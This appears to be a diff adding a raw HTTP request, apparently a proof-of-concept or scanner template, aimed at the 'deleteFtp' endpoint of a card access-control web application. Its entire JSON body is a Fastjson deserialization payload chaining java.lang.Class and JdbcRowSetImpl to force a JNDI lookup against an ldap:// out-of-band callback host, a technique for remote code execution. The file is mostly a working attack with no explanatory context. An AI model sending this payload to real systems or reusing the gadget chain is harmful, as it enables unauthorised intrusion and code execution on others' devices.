@@ -1,0 +1,5 @@
+POST /CardSolution/card/accessControl/swingCardRecord/deleteFtp HTTP/1.1
+Host: 
+Content-Type: application/json
+
+{"ftpUrl":{"e":{"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl"},"f":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://clmmm09r8kkedikc4900otiwibdhw1i7t.oast.fun","autoCommit":true}}}
